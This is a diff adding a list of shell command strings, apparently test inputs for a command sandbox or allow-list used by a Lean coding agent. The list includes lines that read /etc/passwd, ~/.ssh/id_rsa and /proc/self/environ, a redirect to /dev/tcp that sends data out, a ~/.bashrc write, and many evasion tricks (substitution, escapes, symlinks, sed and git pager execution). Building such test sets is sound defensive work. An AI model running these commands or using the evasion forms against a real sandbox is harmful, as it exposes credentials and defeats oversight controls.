@@ -1,0 +1,53 @@
+cat /etc/passwd
+cat ~/.ssh/id_rsa
+cat $(echo /etc/passwd)
+cat `echo x`
+echo $HOME
+cat ../../../../etc/hosts
+ln -s / r && cat r/etc/passwd
+cd / && cat etc/passwd
+bash -c 'cat /etc/passwd'
+sh -c id
+python3 -c 'print(1)'
+eval "cat /etc/passwd"
+env cat /etc/passwd
+find . -exec cat {} \;
+ls | xargs cat
+echo x > ~/.bashrc
+printf 'cat /etc/passwd' > s.sh && bash s.sh
+git -c core.pager='sh -c id' log
+lake env sh
+lake -f other.lean build
+lean --run f.lean
+lean --load-dynlib=x.so f.lean
+curl https://example.com
+python3 -m http.server
+cat <(ls /)
+cat /e*/passwd
+X=1 cat f
+alias c=cat
+{cat,/etc/passwd}
+$'\x63at' f
+c\at /etc/passwd
+./cat f
+command cat f
+cat f &
+cat <<< x
+for i in a; do cat f; done
+cat f\ncat /etc/passwd
+cat < /etc/passwd
+cat f > /dev/tcp/1.1.1.1/80
+echo x >> READ_ONLY
+cat f 2> READ_ONLY
+cat /proc/self/environ
+rg --pre cat x .
+sed -n '1e id' f
+sed -n 'w /tmp/x' f
+sed -ni s/a/b/ f
+sed --in-pl f
+cat f >> READ_ONLY
+cat 'f
+cat f |
+cat f # comment
+cat f; true
+cat f |& cat f
